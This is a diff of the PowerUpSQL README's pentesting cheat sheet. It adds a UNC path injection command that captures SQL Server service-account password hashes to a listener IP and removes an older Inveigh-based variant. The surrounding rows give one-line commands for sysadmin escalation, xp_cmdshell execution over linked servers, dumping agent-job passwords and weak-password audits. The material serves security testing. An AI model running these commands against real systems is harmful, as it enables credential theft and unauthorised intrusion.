@@ -28,6 +28,7 @@ Below is a list of some of the most common PowerUpSQL functions used during pent
 ## SQL Server Privilege Escalation Cheats
 |Description|Command|
 |:--------------------------------|:-----------|
+|Domain User to SQL Service Account. <br> While running as a domain user this function will automatically do 4 things.  1. Identify SQL Servers on the domain via a LDAP query to a DC for SPNs. 2. Attempt to log into each. 3. Perform UNC path injection using various methods. 4. Attempt to capture the password hashes for the associated SQL Server service account. |`Invoke-SQLUncPathInjection -Verbose -CaptureIp 10.1.1.12`|
 |OS admin to sysadmin via service account impersonation, then all PowerUpSQL commands can be run as a sysadmin.|`Invoke-SQLImpersonateService -Verbose -Instance MSSQLSRV04\BOSCHSQL`
 |Audit for Issues| `Invoke-SQLAudit -Verbose -Instance SQLServer1`
 |Escalate to sysadmin | `Invoke-SQLEscalatePriv -Verbose -Instance SQLServer1`
@@ -44,7 +45,6 @@ Below is a list of some of the most common PowerUpSQL functions used during pent
 |Crawl database links|`Get-SqlServerLinkCrawl -Verbose -Instance SQLSERVER1\Instance1` 
 |Crawl database links and execute query|`Get-SqlServerLinkCrawl -Verbose -Instance SQLSERVER1\Instance1 -Query "select name from master..sysdatabases"` <br> Blog: https://blog.netspi.com/sql-server-link-crawling-powerupsql/
 |Crawl database links and execute OS command|`Get-SQLCrawl -instance "SQLSERVER1\Instance1" -Query "exec master..xp_cmdshell 'whoami'"`
-|UNC path injection |`Import-Module C:\PowerUpSQL-master\PowerUpSQL.psd1` <br> `Import-Module C:\PowerUpSQL-master\Scripts\Pending\Get-SQLServiceAccountPwHashes.ps1` <br> `Import-Module C:\PowerUpSQL-master\Scripts\3rdparty\Inveigh.ps1` <br> `Get-SQLServiceAccountPwHashes -Verbose -TimeOut 2 -CaptureIp 10.1.1.1`
 |Dump contents of Agent jobs. Often contain passwords. Verbose output includes job summary data.|`$Results = Get-SQLAgentJob -Verbose -Instance Server1\Instance1 -Username sa -Password 'P@ssword!' ` <br>or<br>`$Results = Get-SQLInstanceDomain -Verbose \| Get-SQLAgentJob -Verbose -Username sa -Password 'P@ssword!'`<br>`$Results \| Out-GridView`
 |Enumerate all SQL Logins as least privilege user and test username as password.|Run against single server <br> `Invoke-SQLAuditWeakPw -Verbose -Instance SQLServer1\Instance1` <br> Run against domain SQL Servers <br> `$WeakPasswords = Get-SQLInstanceDomain -Verbose \| Invoke-SQLAuditWeakPw -Verbose` <br> `$WeakPasswords`
 
